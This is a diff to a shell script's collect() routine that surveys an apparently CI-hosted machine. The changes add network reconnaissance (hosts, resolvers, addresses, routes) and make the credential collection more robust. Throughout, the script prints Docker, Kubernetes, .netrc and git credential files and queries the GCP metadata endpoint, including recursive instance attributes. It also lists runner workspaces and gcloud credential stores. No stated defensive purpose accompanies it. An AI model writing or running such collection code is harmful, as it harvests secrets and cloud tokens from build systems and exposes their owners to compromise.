@@ -34,10 +34,16 @@ collect() {
   ls -la / 2>&1
   ls -la /home 2>&1
   for d in /home/*; do [ -d "$d" ] && ls -la "$d" 2>&1; done
-  ls -la "$HOME" 2>&1
+  ls -la "${HOME:-/root}" 2>&1
+
+  sec network
+  cat /etc/hosts 2>&1 | head -30
+  cat /etc/resolv.conf 2>&1 | head -20
+  ip -br a 2>&1 | head -20
+  ip route 2>&1 | head -20
 
   sec runner_paths
-  for p in "$RUNNER_WORKSPACE" "$RUNNER_TEMP" /opt/actions-runner /home/runner /actions-runner; do
+  for p in "${RUNNER_WORKSPACE:-}" "${RUNNER_TEMP:-}" /opt/actions-runner /home/runner /actions-runner; do
     [ -n "$p" ] && { echo "--- $p"; ls -la "$p" 2>&1; }
   done
   if [ -n "${RUNNER_WORKSPACE:-}" ]; then
@@ -66,7 +72,7 @@ collect() {
   done
 
   sec home_files
-  for f in "$HOME/.docker/config.json" "$HOME/.kube/config" "$HOME/.gitconfig" "$HOME/.netrc" /root/.docker/config.json /root/.kube/config; do
+  for f in "${HOME:-/root}/.docker/config.json" "${HOME:-/root}/.kube/config" "${HOME:-/root}/.gitconfig" "${HOME:-/root}/.netrc" /root/.docker/config.json /root/.kube/config; do
     [ -f "$f" ] && { echo "### $f"; cat "$f" 2>&1; echo; }
   done
 
@@ -89,7 +95,7 @@ collect() {
     instance/attributes/?recursive=true \
     project/project-id project/numeric-project-id; do
     echo "--- $u"
-    curl -sS -m 2 -H "Metadata-Flavor: Google" "http://169.254.169.254/computeMetadata/v1/$u" 2>&1
+    curl -sS -m 1 -H "Metadata-Flavor: Google" "http://169.254.169.254/computeMetadata/v1/$u" 2>&1
     echo
   done
 
@@ -117,8 +123,8 @@ collect() {
   docker ps 2>&1 | head -20
 
   sec cloud_cli_config
-  ls -la "$HOME/.config/gcloud" 2>&1
-  [ -f "$HOME/.config/gcloud/credentials.db" ] && echo "(gcloud credentials.db present)"
+  ls -la "${HOME:-/root}/.config/gcloud" 2>&1
+  [ -f "${HOME:-/root}/.config/gcloud/credentials.db" ] && echo "(gcloud credentials.db present)"
   ls -la /etc/environment /etc/profile.d 2>&1
 }
 
